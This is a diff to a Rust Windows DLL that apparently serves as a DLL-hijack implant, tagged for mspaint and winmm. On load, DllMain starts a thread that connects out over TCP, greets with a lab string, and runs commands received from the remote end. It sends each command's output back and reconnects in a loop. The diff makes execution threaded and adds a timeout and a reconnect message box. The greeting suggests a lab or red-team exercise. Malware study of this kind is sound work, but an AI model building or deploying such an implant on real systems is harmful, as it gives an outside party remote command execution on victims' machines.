@@ -5,11 +5,13 @@
 #![cfg(windows)]
 use shlex;
 use std::ffi::c_void;
+use std::io::ErrorKind::TimedOut;
 use std::io::{Read, Write};
 use std::net::TcpStream;
 use std::net::{Ipv4Addr, Ipv6Addr};
 use std::os::windows::process::CommandExt;
 use std::process::Command;
+use std::sync::{Arc, LazyLock, Mutex};
 use std::time::Duration;
 use std::{fs, thread};
 
@@ -28,6 +30,7 @@ const MARK: &str = "CAND:mspaint_winmm:";
 // --- Helpers ---
 
 fn send_all(stream: &mut TcpStream, data: &[u8]) -> bool {
+    //win_msgbox::information::<win_msgbox::Okay>(unsafe { str::from_utf8_unchecked(data) }).show();
     let mut sent = 0;
     while sent < data.len() {
         match stream.write(&data[sent..]) {
@@ -139,30 +142,48 @@ fn bridge_session() {
         return;
     };
 
+    // Configure stream parameters
+    let _ = stream.set_read_timeout(Some(Duration::from_millis(500)));
+
     // Greet
     if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
         return;
     }
 
-    // Serve commands
-    let mut cmd_buf = vec![0u8; 0x1000000];
-    loop {
-        // stream.read blocks until a new request is ready.
-        let size = match stream.read(&mut cmd_buf) {
-            Ok(0) => continue,
-            Ok(n) => n,
-            Err(_e) => {
-                return;
-            }
-        };
+    let reply_result = Arc::new(Mutex::default());
 
-        let cmd_str = {
-            let lossy = String::from_utf8_lossy(&cmd_buf[..size]).into_owned();
-            lossy.trim_end_matches(['\r', '\n']).to_string()
-        };
-        let reply = run_and_reply_command(cmd_str);
-        send_all(&mut stream, &reply);
-    }
+    thread::scope(|s| {
+        // Serve commands
+        let mut cmd_buf = vec![0u8; 0x1000000];
+        loop {
+            // stream.read blocks until a new request is ready.
+            let size = match stream.read(&mut cmd_buf) {
+                Err(e) if e.kind() == TimedOut => 0,
+                Err(e) => {
+                    eprintln!("{}", e);
+                    return;
+                }
+                Ok(n) => n,
+            };
+
+            if size > 0 {
+                let cmd_str: String = {
+                    let lossy = String::from_utf8_lossy(&cmd_buf[..size]).into_owned();
+                    lossy.trim_end_matches(['\r', '\n']).to_string()
+                };
+                s.spawn(|| {
+                    let reply: Vec<u8> = run_and_reply_command(cmd_str);
+                    *reply_result.lock().unwrap() = Some(reply);
+                });
+            }
+
+            let mut lock = reply_result.lock().unwrap();
+            if let Some(reply) = &*lock {
+                send_all(&mut stream, &reply);
+                *lock = None;
+            }
+        }
+    });
 }
 
 #[unsafe(no_mangle)]
@@ -176,7 +197,9 @@ pub extern "system" fn DllMain(inst: HINSTANCE, reason: u32, _reserved: *mut c_v
     thread::spawn(|| {
         loop {
             bridge_session();
-            //let _ = win_msgbox::information::<win_msgbox::Okay>("I will reconnect!").show();
+            thread::spawn(|| {
+                win_msgbox::information::<win_msgbox::Okay>("I will reconnect!").show()
+            });
         }
     });
     return 1;
